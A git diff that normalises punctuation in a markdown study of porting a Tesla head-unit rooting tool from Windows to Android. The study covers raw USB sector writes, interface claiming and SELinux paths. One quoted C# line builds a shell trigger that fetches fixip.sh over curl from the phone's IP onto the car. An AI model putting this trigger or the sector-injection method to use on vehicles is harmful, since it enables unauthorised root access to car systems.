@@ -1,4 +1,4 @@
-# Tesla Root SSH Ported to Android —— Feasibility Study
+# Tesla Root SSH Ported to Android -- Feasibility Study
 
 > Research Target: `/Users/zhaoyueyin/tesla-rootssh-win` (.NET 10 WinForms, five tabs, 3 backend Python scripts + embedded CPython)
 > Conclusion Date: First-hand verification based on AOSP source code, Android official documentation, and libaums source code
@@ -7,7 +7,7 @@
 
 ## I. Summary in One Sentence
 
-**Porting is feasible, and it is not a "watered-down version" — four out of the five functional modules can be ported 100% equivalently; only one (writing the last sector of the USB drive) requires changing the implementation path and depends on the device model and firmware.**
+**Porting is feasible, and it is not a "watered-down version", four out of the five functional modules can be ported 100% equivalently; only one (writing the last sector of the USB drive) requires changing the implementation path and depends on the device model and firmware.**
 
 | Feature | Android Feasibility | Basis |
 |---|---|---|
@@ -24,7 +24,7 @@
 **Decisive good news**: Although the MAC and ARP table items cannot be obtained, `BuildTrigger()` in the current Windows version only passes a single IP into the USB drive sector:
 
 ```csharp
-// PageHome.cs:177  ——  only IP is used, MAC is not used
+// PageHome.cs:177  --  only IP is used, MAC is not used
 return "/bin/sh -c 'for H in " + ips + "; do curl -fsS -m 3 -o /home/tesla/fixip.sh http://$H:8000/fixip.sh && break; done; ...'";
 ```
 
@@ -48,7 +48,7 @@ if (usb_device_claim_interface(device, interfaceID)) {
 }
 ```
 
-The corresponding Kotlin/Java side is `deviceConnection.claimInterface(usbInterface, true)` — **the second parameter `true` means "disconnect kernel driver when necessary"**.
+The corresponding Kotlin/Java side is `deviceConnection.claimInterface(usbInterface, true)`, **the second parameter `true` means "disconnect kernel driver when necessary"**.
 
 SELinux also confirms that this path is open to regular apps (`private/app.te:157`):
 ```
@@ -97,7 +97,7 @@ Therefore, the mapping for the Android version is:
 Target LBA = bd.blocks - 1     (not blocks - 2)
 ```
 
-Writing incorrectly means writing to the very last sector, which the head unit cannot read — and **without throwing an error**, making it the hardest type of bug to debug.
+Writing incorrectly means writing to the very last sector, which the head unit cannot read, and **without throwing an error**, making it the hardest type of bug to debug.
 
 **Pitfall 2: The endpoint parameter order of `UsbCommunicationFactory` and `UsbMassStorageDevice` is reversed.**
 
@@ -260,7 +260,7 @@ When the phone is already rooted, directly call `open("/dev/block/sdX")` + `lsee
 
 ## VII. Three Things That Need Early Decisions
 
-1. **Precise `sdv` syntax remains unconfirmed** (the Windows version is also stuck here). The Android version inherits the same uncertainty; risk is neither increased nor decreased — but physical device verification is required to ensure that the "Off/On" buttons actually take effect.
+1. **Precise `sdv` syntax remains unconfirmed** (the Windows version is also stuck here). The Android version inherits the same uncertainty; risk is neither increased nor decreased, but physical device verification is required to ensure that the "Off/On" buttons actually take effect.
 2. **The 6410 project currently only has 320 items**. `catalog.tsv` needs expansion; this is platform-independent, but the Android version amplifies this gap (narrow phone screen, paging experience for 320 items is worse than Windows; virtual scrolling must be added).
 3. **The phone's IP changes**. The Windows version relies on `netstat` + user network card re-selection; on Android, IPs change more frequently upon WiFi switching. It is recommended to add "Remember last successful IP" + automatic retry on Tab ①, otherwise head unit revwatch will have to wait 3~5 seconds for an ARP hit.
 
